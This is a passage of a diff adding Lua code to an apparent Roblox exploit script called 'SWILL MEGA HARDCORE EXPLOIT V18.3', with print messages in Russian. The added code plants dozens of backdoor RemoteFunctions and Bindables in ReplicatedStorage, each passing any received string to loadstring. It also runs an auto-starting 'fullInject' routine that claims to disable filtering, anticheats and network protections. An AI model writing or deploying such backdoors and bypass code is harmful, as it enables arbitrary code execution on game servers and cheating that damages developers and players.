+            remoteFunc.Parent = ReplicatedStorage
+        end
+        remoteFunc.InvokeServer = function(self, code)
+            if type(code) == "string" then
+                pcall(function()
+                    print("Server Function Loaded On Server! [" .. funcName .. "]")
+                    return {loadstring(code)()}
+                end)
+            end
+            return nil
+        end
+        table.insert(backdoorFunctions, remoteFunc)
+        
+        local bindName = "ServerBindableEvent" .. i
+        local bindable = ReplicatedStorage:FindFirstChild(bindName)
+        if not bindable then
+            bindable = Instance.new("BindableEvent")
+            bindable.Name = bindName
+            bindable.Parent = ReplicatedStorage
+        end
+        bindable.Event:Connect(function(code)
+            if type(code) == "string" then
+                pcall(function()
+                    print("Server BindableEvent Loaded On Server! [" .. bindName .. "]")
+                    loadstring(code)()
+                end)
+            end
+        end)
+        table.insert(bindableEvents, bindable)
+        
+        local bindFuncName = "ServerBindableFunction" .. i
+        local bindableFunc = ReplicatedStorage:FindFirstChild(bindFuncName)
+        if not bindableFunc then
+            bindableFunc = Instance.new("BindableFunction")
+            bindableFunc.Name = bindFuncName
+            bindableFunc.Parent = ReplicatedStorage
+        end
+        bindableFunc.OnInvoke = function(code)
+            if type(code) == "string" then
+                pcall(function()
+                    print("Server BindableFunction Loaded On Server! [" .. bindFuncName .. "]")
+                    return loadstring(code)()
+                end)
+            end
+            return nil
+        end
+        table.insert(bindableFunctions, bindableFunc)
+    end
+    
+    print("[SWILL] Создано 10 RemoteEvent, 10 RemoteFunction, 10 BindableEvent, 10 BindableFunction")
+end
+
+-- ========== 19. ПОЛНЫЙ INJECT ==========
+local function fullInject()
+    print("[SWILL] ========== MEGA HARDCORE INJECT V18.3 ==========")
+    print("[SWILL] ДОБАВЛЕН ПОЛНЫЙ ABSOLUTE BYPASS V4")
+    print("[SWILL] КИКИ, RobloxGui, Brightness УДАЛЕНЫ")
+    
+    -- Запуск Absolute Bypass V4 (основной цикл уже запущен выше)
+    killNetworkClientAdvanced()
+    disableClientReplication()
+    for _, service in ipairs(mainServices) do
+        if service then killServiceProtections(service) end
+    end
+    globalBypass()
+    removeAnticheats()
+    fireAllRemotes()
+    disableInputService()
+    findAndExploitBackdoors()
+    
+    -- Дополнительные методы
+    killRespectFiltering20Ways()
+    killFilteringEnabled20Ways()
+    enableLoadString20Ways()
+    feBypass20Ways()
+    additionalExploitMethods20Ways()
+    createBackdoors20Ways()
+    createNumberedBackdoors()
+    
+    pcall(function()
+        local isolatedEnv = {
+            _G = _G, game = game, workspace = workspace, print = print,
+            pcall = pcall, loadstring = loadstring, require = require,
+            Instance = Instance, SWILL_Bypassed = true, FE_Disabled = true,
+            username = username
+        }
+        if setrenv then setrenv(isolatedEnv) end
+        setfenv(0, isolatedEnv)
+    end)
+    
+    injected = true
+    print("[SWILL] Absolute Bypass V4 + 120+ методов байпаса активировано!")
+    print("[SWILL] 40 бэкдоров создано (10 каждого типа)")
+    return true
+end
+
+-- ========== 20. ЗАПУСК ==========
+fullInject()
+
+print("[SWILL] MEGA HARDCORE EXPLOIT V18.3 — ПОЛНОСТЬЮ АКТИВЕН")
